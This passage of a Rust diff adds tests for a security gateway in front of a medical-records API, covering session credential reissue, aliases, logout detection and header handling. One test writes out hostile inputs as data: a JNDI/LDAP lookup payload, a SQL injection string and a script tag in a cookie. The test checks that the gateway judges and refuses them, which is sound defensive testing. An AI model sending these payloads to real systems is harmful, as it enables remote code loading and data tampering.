 
     /// A site whose comment list names each author, a doctor, as a user-class object, next to the
@@ -8839,6 +9160,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/7005", "doctor-a", 1_000)
                 },
             )
@@ -8915,6 +9237,7 @@ mod tests {
                     &site,
                     &RequestFacts {
                         method_overrides: &overrides,
+                        headers: &[],
                         ..call_as(
                             "POST",
                             "/api/patients/7005",
@@ -9227,6 +9550,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/8", "doctor-a", 3_000)
                 },
             )
@@ -9257,6 +9581,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/8", "doctor-a", 1_000)
                 },
             )
@@ -9751,6 +10076,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("GET", "/api/admin/reports", "root", 1_000)
                 },
             )
@@ -9856,6 +10182,7 @@ mod tests {
         let overrides = ["DELETE".to_owned()];
         let request = RequestFacts {
             method_overrides: &overrides,
+            headers: &[],
             ..call_as("POST", "/api/patients/7005", "doctor-a", 1_000)
         };
         let first = judge.judge(&site, &request).await;
@@ -9878,6 +10205,7 @@ mod tests {
                 &site,
                 &RequestFacts {
                     method_overrides: &overrides,
+                    headers: &[],
                     ..call_as("POST", "/api/patients/7005", "doctor-a", 2_000)
                 },
             )
@@ -9966,6 +10294,7 @@ mod tests {
                 typed: &[],
                 echo: &[],
                 skip_learning: false,
+                password: false,
             },
         );
         assert!(observed.issued_session.is_some());
@@ -10283,6 +10612,7 @@ mod tests {
             route: None,
             request_headers: &[],
             method_overrides: &[],
+            headers: &[],
             method: "POST",
             content_type: Some("text/plain"),
             body: body.as_bytes(),
@@ -10300,6 +10630,7 @@ mod tests {
                 typed: &verdict.typed,
                 echo: &verdict.echo,
                 skip_learning: verdict.skip_learning,
+                password: verdict.password,
                 path: "/login",
                 body: br#"{"items":[{"id":"P-0000066"}]}"#,
                 ..list_response("", 1_500)
@@ -11270,6 +11601,7 @@ mod tests {
                 typed: &login.typed,
                 echo: &login.echo,
                 skip_learning: login.skip_learning,
+                password: login.password,
                 ..json_login(login_body.as_bytes(), "10.0.0.1", 3_001)
             },
         );
@@ -11375,6 +11707,1077 @@ mod tests {
                 completed.kind.as_str()
             ),
             ("true", true, "input")
+        );
+    }
+
+    // Credential reissue (docs/01 section 1.2).
+
+    /// The credential a session starts with, and the one the origin reissues it as. Both are
+    /// longer than `LOGIN_CREDENTIAL_CHARS`.
+    const OLD: &str = "alice-session-0000-aaaa";
+    const NEW: &str = "alice-session-0000-bbbb";
+
+    /// The origin's answer to `old` on `path` that sets `new` as the session credential.
+    fn reissue<'a>(old: &'a str, new: &'a str, path: &'a str, status: u16) -> Observation<'a> {
+        Observation {
+            issued_credential: Some(new),
+            path,
+            status,
+            body: br#"{"ok":"yes"}"#,
+            ..list_response(old, 2_000)
+        }
+    }
+
+    /// A judge, its fake Jev and an enforcing site whose session `OLD` has seen patients 7 and 9.
+    fn rotating() -> (FakeJev, Judge<FakeJev>, SiteSpec) {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        judge.observe(&site, &list_response(OLD, 0));
+        (fake, judge, site)
+    }
+
+    #[tokio::test]
+    async fn a_reissued_credential_continues_the_session() {
+        let (fake, judge, site) = rotating();
+        let before = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 1_000))
+            .await;
+        assert_eq!(before.record.decision_path, DecisionPath::FastAllow);
+        let summary = judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        assert_eq!(summary.fresh, None);
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert!(after.forward);
+        assert_eq!(after.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+        assert_eq!(after.record.session, before.record.session);
+        assert!(!after.record.session.is_empty());
+        assert_eq!(judge.session_count(), 1);
+    }
+
+    /// A value learned from a path that carried the old credential is shown, after the reissue and
+    /// from the alias, without it: the session holds only a digest of each credential, so the
+    /// text has to be made without it when it is learned.
+    #[tokio::test]
+    async fn a_credential_in_a_learned_path_is_not_shown_through_its_alias() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        let path = format!("/share/{OLD}");
+        judge.observe(
+            &site,
+            &Observation {
+                path: &path,
+                ..list_response(OLD, 0)
+            },
+        );
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        fake.answer("ALLOW", "BENIGN");
+        // 7 was shown by the path above; 8 never was, so the request goes to Jev with 7's sources.
+        let verdict = judge
+            .judge(&site, &get("/api/patients/7/8", None, Some(NEW), 3_000))
+            .await;
+        let record = serde_json::to_string(&verdict.record).unwrap();
+        assert!(!record.contains(OLD), "{record}");
+        assert!(
+            record.contains("<redacted>"),
+            "the sighting is still shown: {record}"
+        );
+        let sent = fake.sent();
+        assert!(!sent.is_empty(), "the request reached Jev");
+        for body in &sent {
+            assert!(!body.contains(OLD), "{body}");
+        }
+    }
+
+    /// The seventeenth alias pushes the oldest one out. When the response that issues it answers
+    /// a request sent under that oldest alias, what it showed is still learned.
+    #[tokio::test]
+    async fn a_full_alias_list_still_learns_from_the_response_that_pushes_one_out() {
+        let (fake, judge, site) = rotating();
+        let alias = |index: usize| format!("alice-session-0000-{index:04}");
+        for index in 1..=16 {
+            let issued = alias(index);
+            let summary = judge.observe(&site, &reissue(OLD, &issued, "/api/ping", 200));
+            assert_eq!(summary.fresh, None, "{index}");
+        }
+        let (oldest, newest) = (alias(1), alias(17));
+        let summary = judge.observe(
+            &site,
+            &Observation {
+                body: br#"{"items":[{"id":"55","name":"C"}]}"#,
+                ..reissue(&oldest, &newest, "/api/patients", 200)
+            },
+        );
+        assert_eq!(summary.fresh, None);
+        assert_eq!(judge.session_count(), 1);
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/55", None, Some(&newest), 3_000))
+            .await;
+        assert!(after.forward);
+        assert_eq!(after.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn the_old_credential_still_reaches_the_session() {
+        let (fake, judge, site) = rotating();
+        let before = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 1_000))
+            .await;
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        let again = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_000))
+            .await;
+        assert_eq!(again.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(again.record.session, before.record.session);
+        assert_eq!(fake.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn continued_is_written_once_for_a_new_alias() {
+        let (_fake, judge, site) = rotating();
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        let continued = |verdict: &Judgement| {
+            verdict
+                .record
+                .trace
+                .session
+                .as_ref()
+                .and_then(|session| session.continued)
+        };
+        let old = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_000))
+            .await;
+        assert_eq!(continued(&old), None, "the credential that set it up");
+        let first = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_100))
+            .await;
+        assert_eq!(continued(&first), Some(Continued::Issued));
+        let second = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_200))
+            .await;
+        assert_eq!(continued(&second), None);
+    }
+
+    #[tokio::test]
+    async fn a_reissue_does_not_write_an_issued_session() {
+        let (_fake, judge, site) = rotating();
+        let summary = judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        assert_eq!(summary.issued_session, None);
+        // A credential that is a session of its own is still written as before.
+        let other = judge.observe(
+            &site,
+            &Observation {
+                issued_credential: Some("bob-session-0000-cccc"),
+                ..list_response("bob-session-0000-dddd", 2_500)
+            },
+        );
+        assert!(other.issued_session.is_some());
+    }
+
+    #[tokio::test]
+    async fn a_redirect_that_reissues_continues_too() {
+        let (fake, judge, site) = rotating();
+        let summary = judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 302));
+        assert_eq!(summary.fresh, None);
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert_eq!(after.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(judge.session_count(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_short_reissued_value_starts_its_own_session() {
+        let (fake, judge, site) = rotating();
+        judge.observe(&site, &reissue(OLD, "alice2", "/api/ping", 200));
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some("alice2"), 3_000))
+            .await;
+        assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_reissue_after_a_password_request_starts_over() {
+        let requests: [(&str, Option<&str>, &str, &[u8]); 3] = [
+            (
+                "POST",
+                Some("application/json"),
+                "",
+                br#"{"password":"x1y2z3w4"}"#,
+            ),
+            (
+                "POST",
+                Some("application/x-www-form-urlencoded"),
+                "",
+                b"user=alice&passwd=x1y2z3w4",
+            ),
+            ("POST", None, "pwd=x1y2z3w4", b""),
+        ];
+        for (method, content_type, query, body) in requests {
+            let (fake, judge, site) = rotating();
+            fake.answer("ALLOW", "BENIGN");
+            let login = judge
+                .judge(
+                    &site,
+                    &RequestFacts {
+                        method,
+                        content_type,
+                        body,
+                        query: (!query.is_empty()).then_some(query),
+                        ..get("/api/profile", None, Some(OLD), 1_000)
+                    },
+                )
+                .await;
+            assert!(login.forward, "{body:?}");
+            assert!(login.password, "{body:?}");
+            let summary = judge.observe(
+                &site,
+                &Observation {
+                    password: login.password,
+                    ..reissue(OLD, NEW, "/api/profile", 200)
+                },
+            );
+            assert_eq!(summary.fresh, Some(Fresh::Login), "{body:?}");
+            fake.answer("DENY", "BENIGN");
+            let calls = fake.calls();
+            let after = judge
+                .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+                .await;
+            assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+            assert_eq!(fake.calls(), calls + 1, "{body:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_reissue_after_an_unread_request_starts_over() {
+        let (fake, judge, site) = rotating();
+        let summary = judge.observe(
+            &site,
+            &Observation {
+                // The edge hands the judge `password: true` when the request's values were not
+                // all read.
+                password: true,
+                ..reissue(OLD, NEW, "/api/ping", 200)
+            },
+        );
+        assert_eq!(summary.fresh, Some(Fresh::Login));
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+    }
+
+    #[test]
+    fn a_truncated_request_may_carry_a_password() {
+        let mut extracted = ExtractedRequest::default();
+        assert!(!carries_password(&extracted));
+        extracted.truncated = true;
+        assert!(carries_password(&extracted));
+    }
+
+    #[test]
+    fn logout_paths_are_told_by_their_last_segment() {
+        for path in [
+            "/logout",
+            "/api/auth/sign-out",
+            "/Account/LogOff",
+            "/users/sign_out",
+            "/logout.php",
+            "/api/logout/",
+            "/signoff",
+        ] {
+            assert!(is_logout_path(path), "{path}");
+        }
+        for path in [
+            "/api/blogout",
+            "/api/logouts/7",
+            "/logout/7",
+            "/api/patients",
+            "/",
+            "",
+        ] {
+            assert!(!is_logout_path(path), "{path}");
+        }
+    }
+
+    #[tokio::test]
+    async fn a_reissue_on_a_logout_path_starts_over() {
+        for path in [
+            "/logout",
+            "/api/auth/sign-out",
+            "/Account/LogOff",
+            "/users/sign_out",
+            "/logout.php",
+        ] {
+            let (fake, judge, site) = rotating();
+            let summary = judge.observe(&site, &reissue(OLD, NEW, path, 200));
+            assert_eq!(summary.fresh, Some(Fresh::Logout), "{path}");
+            fake.answer("DENY", "BENIGN");
+            let after = judge
+                .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+                .await;
+            assert_ne!(
+                after.record.decision_path,
+                DecisionPath::FastAllow,
+                "{path}"
+            );
+        }
+        for path in ["/api/blogout", "/api/logouts/7"] {
+            let (_fake, judge, site) = rotating();
+            let summary = judge.observe(&site, &reissue(OLD, NEW, path, 200));
+            assert_eq!(summary.fresh, None, "{path}");
+            let after = judge
+                .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+                .await;
+            assert_eq!(
+                after.record.decision_path,
+                DecisionPath::FastAllow,
+                "{path}"
+            );
+        }
+    }
+
+    #[tokio::test]
+    async fn a_reissued_token_for_another_subject_starts_over() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        let one = crate::subject::tests::token(r#"{"sub":"u1","iat":1}"#);
+        let same = crate::subject::tests::token(r#"{"sub":"u1","iat":2}"#);
+        let other = crate::subject::tests::token(r#"{"sub":"u2","iat":3}"#);
+        judge.observe(&site, &list_response(&one, 0));
+        let renewed = judge.observe(&site, &reissue(&one, &same, "/api/ping", 200));
+        assert_eq!(renewed.fresh, None);
+        let switched = judge.observe(&site, &reissue(&one, &other, "/api/ping", 200));
+        assert_eq!(switched.fresh, Some(Fresh::Subject));
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(&other), 3_000))
+            .await;
+        assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+        let kept = judge
+            .judge(&site, &get("/api/patients/7", None, Some(&same), 3_100))
+            .await;
+        assert_eq!(kept.record.decision_path, DecisionPath::FastAllow);
+    }
+
+    /// An identity site whose session `OLD` is user DR-A, has seen patients 7 and 9, and was
+    /// reissued as `NEW`.
+    fn identified() -> (FakeJev, Judge<FakeJev>, SiteSpec) {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = identity_site();
+        judge.observe(
+            &site,
+            &home_for(OLD, br#"{"doctor":{"id":"DR-A"},"role":"Admin"}"#),
+        );
+        judge.observe(&site, &list_response(OLD, 500));
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        (fake, judge, site)
+    }
+
+    #[tokio::test]
+    async fn another_user_under_the_same_credential_starts_over() {
+        let (fake, judge, site) = identified();
+        let summary = judge.observe(&site, &home_for(NEW, br#"{"doctor":{"id":"DR-B"}}"#));
+        assert_eq!(summary.fresh, Some(Fresh::Identity));
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+        let tag = identity_of(&after.record).expect("the new user is declared");
+        assert_eq!(tag.role, None);
+        assert_eq!(judge.session_count(), 1);
+    }
+
+    #[tokio::test]
+    async fn an_identity_change_drops_the_aliases_too() {
+        let (fake, judge, site) = identified();
+        judge.observe(&site, &home_for(NEW, br#"{"doctor":{"id":"DR-B"}}"#));
+        fake.answer("DENY", "BENIGN");
+        let old = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_000))
+            .await;
+        assert!(old.record.session.is_empty(), "OLD names no session now");
+        assert_ne!(old.record.decision_path, DecisionPath::FastAllow);
+    }
+
+    #[tokio::test]
+    async fn the_same_user_again_changes_nothing() {
+        let (fake, judge, site) = identified();
+        let again = judge.observe(&site, &home_for(NEW, br#"{"doctor":{"id":"DR-A"}}"#));
+        assert_eq!(again.fresh, None);
+        // The same user from another organization, and a value the request itself sent.
+        let org = judge.observe(
+            &site,
+            &home_for(NEW, br#"{"doctor":{"id":"DR-A"},"org":"o2"}"#),
+        );
+        assert_eq!(org.fresh, None);
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_000))
+            .await;
+        assert_eq!(after.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(
+            identity_of(&after.record)
+                .and_then(|tag| tag.role)
+                .as_deref(),
+            Some("admin"),
+            "an administrator stays one after a reissue"
+        );
+        assert_eq!(judge.session_count(), 1);
+    }
+
+    #[tokio::test]
+    async fn a_value_issued_to_two_sessions_belongs_to_neither() {
+        let (fake, judge, site) = rotating();
+        let bob = "bob-session-0000-eeee";
+        judge.observe(&site, &list_response(bob, 100));
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        let shared = judge.observe(&site, &reissue(bob, NEW, "/api/ping", 200));
+        assert_eq!(shared.fresh, Some(Fresh::Shared));
+        fake.answer("DENY", "BENIGN");
+        let held = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert_ne!(held.record.decision_path, DecisionPath::FastAllow);
+        let alice = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_100))
+            .await;
+        assert_eq!(alice.record.decision_path, DecisionPath::FastAllow);
+        assert_ne!(held.record.session, alice.record.session);
+    }
+
+    #[tokio::test]
+    async fn a_credential_with_its_own_session_is_not_taken_over() {
+        let (fake, judge, site) = rotating();
+        let bob = "bob-session-0000-eeee";
+        judge.observe(&site, &list_response(bob, 100));
+        let summary = judge.observe(&site, &reissue(OLD, bob, "/api/ping", 200));
+        assert_eq!(summary.fresh, None);
+        assert_eq!(judge.session_count(), 2);
+        fake.answer("DENY", "BENIGN");
+        let alice = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 3_000))
+            .await;
+        let theirs = judge
+            .judge(&site, &get("/api/patients/7", None, Some(bob), 3_100))
+            .await;
+        assert_ne!(alice.record.session, theirs.record.session);
+    }
+
+    #[tokio::test]
+    async fn an_unrecognized_credential_gains_no_alias() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce""#);
+        // The origin never answered an entry to `OLD`, so no session exists to continue.
+        judge.observe(
+            &site,
+            &Observation {
+                body: br#"{"ok":"yes"}"#,
+                path: "/api/ping",
+                issued_credential: Some(NEW),
+                ..list_response(OLD, 0)
+            },
+        );
+        // What it issued is a session of its own, as before (docs/01 section 1.2, rule S1): it is
+        // not a key of a session of `OLD`, which has none.
+        assert_eq!(judge.session_count(), 1);
+        fake.answer("DENY", "BENIGN");
+        let old = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 1_000))
+            .await;
+        assert!(old.record.session.is_empty());
+        let new = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 1_100))
+            .await;
+        assert!(!new.record.session.is_empty());
+        assert_eq!(new.record.trace.session.and_then(|s| s.continued), None);
+    }
+
+    #[tokio::test]
+    async fn a_would_block_response_reissues_nothing() {
+        let (fake, judge, site) = rotating();
+        judge.observe(
+            &site,
+            &Observation {
+                would_block: true,
+                ..reissue(OLD, NEW, "/api/ping", 200)
+            },
+        );
+        fake.answer("DENY", "BENIGN");
+        let after = judge
+            .judge(&site, &get("/api/patients/7", None, Some(NEW), 3_000))
+            .await;
+        assert_ne!(after.record.decision_path, DecisionPath::FastAllow);
+    }
+
+    #[tokio::test]
+    async fn aliases_share_one_call_budget() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site(r#","mode":"enforce","advanced":{"session_calls_per_minute":2}"#);
+        judge.observe(&site, &list_response(OLD, 0));
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        for (index, credential) in [OLD, NEW].into_iter().enumerate() {
+            let query = format!("q=v{index}x");
+            let verdict = judge
+                .judge(
+                    &site,
+                    &get("/api/search", Some(&query), Some(credential), 3_000),
+                )
+                .await;
+            assert!(verdict.forward, "{credential}");
+        }
+        let over = judge
+            .judge(
+                &site,
+                &get("/api/search", Some("q=over1x"), Some(OLD), 4_000),
+            )
+            .await;
+        assert!(!over.forward);
+        assert_eq!(over.refuse_status, 429);
+        assert_eq!(
+            over.record.jev.unwrap().failure.as_deref(),
+            Some("JEV_CALL_LIMIT")
+        );
+        assert_eq!(fake.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn an_alias_reuses_a_cached_allow() {
+        let (fake, judge, site) = rotating();
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        fake.answer("ALLOW", "BENIGN");
+        let first = judge
+            .judge(
+                &site,
+                &get("/api/search", Some("q=once1x"), Some(OLD), 3_000),
+            )
+            .await;
+        assert_eq!(first.record.decision_path, DecisionPath::JevAllow);
+        let second = judge
+            .judge(
+                &site,
+                &get("/api/search", Some("q=once1x"), Some(NEW), 3_100),
+            )
+            .await;
+        assert!(second.forward);
+        assert_eq!(fake.calls(), 1, "the allow was reused");
+    }
+
+    #[tokio::test]
+    async fn a_reissue_does_not_launder_an_echo() {
+        let (fake, judge, site) = rotating();
+        let search = judge
+            .judge(
+                &site,
+                &get("/api/search", Some("patientId=P-0000099"), Some(OLD), 1_000),
+            )
+            .await;
+        assert!(search.forward);
+        // The response echoes the sent id and sets the new credential on the same answer.
+        judge.observe(
+            &site,
+            &Observation {
+                issued_credential: Some(NEW),
+                ..answered(
+                    &search,
+                    "/api/search",
+                    br#"{"patientId":"P-0000099","results":[]}"#,
+                    OLD,
+                )
+            },
+        );
+        fake.answer("DENY", "BENIGN");
+        let object = judge
+            .judge(
+                &site,
+                &get("/api/patients/P-0000099", None, Some(NEW), 2_000),
+            )
+            .await;
+        assert!(!object.forward);
+    }
+
+    #[tokio::test]
+    async fn a_response_that_sets_the_alias_again_keeps_the_session() {
+        let (fake, judge, site) = rotating();
+        let before = judge
+            .judge(&site, &get("/api/patients/7", None, Some(OLD), 1_000))
+            .await;
+        judge.observe(&site, &reissue(OLD, NEW, "/api/ping", 200));
+        // A sliding cookie: the request carries the alias and the origin sets it again.
+        let summary = judge.observe(&site, &reissue(NEW, NEW, "/api/ping", 200));
+        assert_eq!(summary.fresh, None);
+        assert_eq!(summary.issued_session, None);
+        assert_eq!(
+            judge.session_count(),
+            1,
+            "no context opened under the alias"
+        );
+        let alias = judge.session_key(site.name(), NEW);
+        let context = judge.session_key(site.name(), OLD);
+        assert_eq!(
+            judge.site(site.name()).lock().store.owner_of(&alias, 2_500),
+            Some(context)
+        );
+        fake.answer("DENY", "BENIGN");
+        for credential in [NEW, OLD] {
+            let after = judge
+                .judge(
+                    &site,
+                    &get("/api/patients/7", None, Some(credential), 3_000),
+                )
+                .await;
+            assert!(after.forward, "{credential}");
+            assert_eq!(after.record.decision_path, DecisionPath::FastAllow);
+            assert_eq!(after.record.session, before.record.session);
+        }
+        assert_eq!(fake.calls(), 0);
+        assert_eq!(judge.session_count(), 1);
+    }
+
+    /// A reissue across a boundary opens a session, so it needs room under the global limit.
+    #[tokio::test]
+    async fn a_reissue_that_starts_over_makes_room_globally() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let emr = site(r#","mode":"enforce""#);
+        let clinic = other_site();
+        {
+            let entry = judge.site(clinic.name());
+            let mut guard = entry.lock();
+            let before = guard.store.len();
+            for i in 0..(SESSIONS_MAX - 1) {
+                let id = judge.session_key(clinic.name(), &format!("u-{i}"));
+                let origin = judge.origin_key(&format!("10.1.{}.{}:0", i / 250, i % 250));
+                guard.store.session(id, origin, 100 + i as u64);
+            }
+            judge.sync_store(before, &mut guard.store);
+        }
+        judge.observe(&emr, &list_response(OLD, 1_000_000));
+        assert_eq!(judge.session_count(), SESSIONS_MAX);
+        let summary = judge.observe(&emr, &reissue(OLD, NEW, "/api/logout", 200));
+        assert_eq!(summary.fresh, Some(Fresh::Logout));
+        assert_eq!(judge.session_count(), SESSIONS_MAX);
+        let entry = judge.site(emr.name());
+        let guard = entry.lock();
+        let old = judge.session_key(emr.name(), OLD);
+        let new = judge.session_key(emr.name(), NEW);
+        assert!(guard.store.contains(&old, 2_000));
+        assert!(guard.store.contains(&new, 2_000));
+    }
+
+    /// A reissue that comes with another user ends the session, and the two credentials then need
+    /// sessions of their own: that needs room under the global limit too.
+    #[tokio::test]
+    async fn an_identity_change_with_a_reissue_makes_room_globally() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = identity_site();
+        let clinic = other_site();
+        {
+            let entry = judge.site(clinic.name());
+            let mut guard = entry.lock();
+            let before = guard.store.len();
+            for i in 0..(SESSIONS_MAX - 1) {
+                let id = judge.session_key(clinic.name(), &format!("u-{i}"));
+                let origin = judge.origin_key(&format!("10.1.{}.{}:0", i / 250, i % 250));
+                guard.store.session(id, origin, 100 + i as u64);
+            }
+            judge.sync_store(before, &mut guard.store);
+        }
+        judge.observe(
+            &site,
+            &Observation {
+                now_ms: 1_000_000,
+                ..home_for(OLD, br#"{"doctor":{"id":"DR-A"},"role":"Admin"}"#)
+            },
+        );
+        assert_eq!(judge.session_count(), SESSIONS_MAX);
+        let summary = judge.observe(
+            &site,
+            &Observation {
+                issued_credential: Some(NEW),
+                now_ms: 1_000_100,
+                ..home_for(OLD, br#"{"doctor":{"id":"DR-B"}}"#)
+            },
+        );
+        assert_eq!(summary.fresh, Some(Fresh::Identity));
+        assert!(
+            judge.session_count() <= SESSIONS_MAX,
+            "{}",
+            judge.session_count()
+        );
+    }
+
+    /// The headers of a request as the gateway hands them over.
+    fn pairs(list: &[(&str, &str)]) -> Vec<(String, String)> {
+        list.iter()
+            .map(|(name, value)| ((*name).to_owned(), (*value).to_owned()))
+            .collect()
+    }
+
+    /// `GET /api/patients` by the session `alice` with `headers`.
+    fn with_headers(headers: &[(String, String)], now_ms: u64) -> RequestFacts<'_> {
+        RequestFacts {
+            headers,
+            ..get("/api/patients", None, Some("alice"), now_ms)
+        }
+    }
+
+    #[tokio::test]
+    async fn ordinary_browser_headers_are_not_request_values() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        confirm(&judge, &site, "alice");
+        let headers = pairs(&[
+            ("host", "emr.test"),
+            (
+                "user-agent",
+                "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.0.0 Safari/537.36",
+            ),
+            (
+                "accept",
+                "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            ),
+            ("accept-language", "zh-CN,zh;q=0.9,en;q=0.8"),
+            ("referer", "https://emr.test/app/patients?page=2"),
+            (
+                "sec-ch-ua",
+                "\"Chromium\";v=\"126\", \"Not;A=Brand\";v=\"24\"",
+            ),
+            ("if-none-match", "W/\"abc\""),
+            ("cookie", "SID=alice; theme=dark; lang=zh-CN"),
+        ]);
+        let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+        assert!(verdict.forward);
+        assert_eq!(verdict.record.decision_path, DecisionPath::FastAllow);
+        assert_eq!(fake.calls(), 0);
+        assert!(
+            verdict
+                .record
+                .trace
+                .values
+                .iter()
+                .all(|value| !value.at.starts_with("header.") && !value.at.starts_with("cookie."))
+        );
+    }
+
+    #[tokio::test]
+    async fn an_injected_header_or_cookie_value_is_judged_and_refused() {
+        let cases = [
+            ("user-agent", "${jndi:ldap://x/a}", "header.user-agent"),
+            ("x-forwarded-for", "1' OR '1'='1", "header.x-forwarded-for"),
+            ("referer", "https://emr.test/a?q=%27", "header.referer"),
+            ("cookie", "SID=alice; theme=<script>", "cookie.theme"),
+        ];
+        for (name, value, at) in cases {
+            let fake = FakeJev::new();
+            let judge = judge(&fake);
+            let site = site("");
+            confirm(&judge, &site, "alice");
+            let headers = pairs(&[(name, value)]);
+            // Judged benign: the value went to Jev, as a header, and the request goes through.
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert!(verdict.forward, "{at}");
+            assert_eq!(fake.calls(), 1, "{at}");
+            let state = &fake.sent()[0];
+            assert!(state.contains(&format!(r#""at":"{at}""#)), "{at}: {state}");
+            assert!(state.contains(r#""kind":"header""#), "{at}: {state}");
+            let shown = verdict
+                .record
+                .trace
+                .values
+                .iter()
+                .find(|item| item.at == at)
+                .unwrap();
+            assert!(!shown.verified);
+            // Judged an attack: the request is refused.
+            let fake = FakeJev::new();
+            fake.answer("ALLOW", "ATTACK");
+            let judge = self::judge(&fake);
+            let site = self::site(r#","mode":"enforce""#);
+            confirm(&judge, &site, "alice");
+            let verdict = judge.judge(&site, &with_headers(&headers, 1_000)).await;
+            assert!(!verdict.forward, "{at}");
+            assert_eq!(verdict.record.decision_path, DecisionPath::JevDeny, "{at}");
+        }
+    }
+
+    #[tokio::test]
+    async fn headers_that_carry_credentials_never_reach_a_state_or_a_trace() {
+        let fake = FakeJev::new();
+        let judge = judge(&fake);
+        let site = site("");
+        // The session's own cookie holds a special character too, so only the exemption of the
+        // credential cookie keeps it out.
+        confirm(&judge, &site, "al'ice");
+        // Every one of them holds a special character, so only the name keeps it out.
+        let headers = pairs(&[
+            ("authorization", "Bearer \"abc'def\""),
+            ("proxy-authorization", "Basic 'x'"),
+            ("x-api-token", "tok'en-1"),
+            ("sec-fetch-site", "a'b"),
+            ("if-match", "\"etag'1\""),
+            ("content-type", "text/x'y"),
+            ("cookie", "SID=al'ice; csrf_token=t'k; remember_me=ok"),
+            // Not special, so not a value either.
+            ("x-trace", "plain"),
+            // The one value that is judged, to make the call that the others would show in.
+            ("x-probe", "p'q"),
+        ]);
+        let request = RequestFacts {
+            headers: &headers,
+            ..get("/api/patients", None, Some("al'ice"), 1_000)
+        };
+        let verdict = judge.judge(&site, &request).await;
+        assert_eq!(fake.calls(), 1);
+        let state = fake.sent()[0].clone();
+        let trace = serde_json::to_string(&verdict.record.trace).unwrap();
+        for secret in [
+            "abc'def", "Basic", "tok'en-1", "etag'1", "t'k", "al'ice", "x'y",
+        ] {
